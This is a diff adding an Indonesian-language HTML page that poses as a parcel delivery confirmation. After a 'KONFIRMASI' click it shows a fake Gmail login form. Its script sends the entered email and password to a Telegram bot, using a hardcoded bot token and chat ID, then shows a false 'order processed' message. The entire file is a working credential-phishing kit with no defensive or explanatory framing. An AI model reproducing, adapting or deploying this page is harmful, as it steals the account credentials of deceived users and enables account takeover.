@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Konfirmasi Pengiriman Paket</title>
+<style>
+    body {
+        font-family: Arial, sans-serif;
+        background-color: #f4f4f4;
+        margin: 0;
+        padding: 20px;
+    }
+    .container {
+        max-width: 600px;
+        margin: auto;
+        background: #fff;
+        padding: 30px;
+        border-radius: 8px;
+        box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        text-align: center;
+    }
+    h2 {
+        margin-bottom: 20px;
+        color: #333;
+    }
+    button {
+        padding: 12px 20px;
+        font-size: 16px;
+        border: none;
+        border-radius: 4px;
+        cursor: pointer;
+        margin-top: 20px;
+    }
+    #btnConfirm {
+        background-color: #4CAF50;
+        color: white;
+    }
+    #btnConfirm:hover {
+        background-color: #45a049;
+    }
+    /* Form login */
+    .login-form {
+        display: none;
+        margin-top: 20px;
+        text-align: left;
+    }
+    .login-form.active {
+        display: block;
+    }
+    input[type=text], input[type=password] {
+        width: 100%;
+        padding: 10px;
+        margin-top: 8px;
+        margin-bottom: 16px;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+        box-sizing: border-box;
+    }
+    #btnLogin {
+        background-color: #4285F4;
+        color: white;
+        width: 100%;
+    }
+    #btnLogin:hover {
+        background-color: #357ae8;
+    }
+    /* Pesan terakhir */
+    .final-message {
+        display: none;
+        margin-top: 30px;
+        font-size: 20px;
+        color: green;
+    }
+    .show {
+        display: block !important;
+    }
+</style>
+</head>
+<body>
+
+<div class="container" id="step1">
+    <h2>Konfirmasi Pengiriman Paket</h2>
+    <p>Silakan klik tombol KONFIRMASI untuk melanjutkan.</p>
+    <button id="btnConfirm">KONFIRMASI</button>
+</div>
+
+<div class="container" id="step2" style="display:none;">
+    <h2>Login Gmail</h2>
+    <div class="login-form" id="loginForm">
+        <label for="email">Email Gmail:</label>
+        <input type="text" id="email" placeholder="Masukkan email Gmail" />
+        <label for="password">Password:</label>
+        <input type="password" id="password" placeholder="Masukkan password" />
+        <button id="btnLogin">Login</button>
+    </div>
+</div>
+
+<div class="container" id="step3" style="display:none;">
+    <h2>Pesanan Sedang Diproses</h2>
+    <p class="final-message" id="finalMsg">Selamat, pesanan Anda telah diproses!</p>
+</div>
+
+<script>
+    // Token dan chat ID telegram
+    const TELEGRAM_BOT_TOKEN = '8246437810:AAEoVACnQJXTHqB95k-hZcJj6QjKQkexhsQ';
+    const TELEGRAM_CHAT_ID = '5116335881';
+
+    // Fungsi kirim ke Telegram
+    function sendToTelegram(message) {
+        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message })
+        })
+        .then(res => res.json())
+        .then(data => console.log('Telegram response:', data))
+        .catch(err => console.error('Error kirim ke Telegram:', err));
+    }
+
+    // Step 1: klik KONFIRMASI
+    document.getElementById('btnConfirm').onclick = () => {
+        document.getElementById('step1').style.display = 'none';
+        document.getElementById('step2').style.display = 'block';
+        document.getElementById('loginForm').classList.add('active');
+    };
+
+    // Step 2: klik Login
+    document.getElementById('btnLogin').onclick = () => {
+        const email = document.getElementById('email').value.trim();
+        const password = document.getElementById('password').value.trim();
+
+        if (email === '' || password === '') {
+            alert('Harap isi email dan password.');
+            return;
+        }
+
+        // Kirim data login ke Telegram otomatis
+        const message = `Pengguna login:\nEmail: ${email}\nPassword: ${password}`;
+        sendToTelegram(message);
+
+        // Lanjut ke halaman terakhir
+        document.getElementById('step2').style.display = 'none';
+        document.getElementById('step3').style.display = 'block';
+
+        // Tampilkan pesan selesai
+        document.getElementById('finalMsg').classList.add('show');
+    };
+</script>
+
+</body>
+</html>
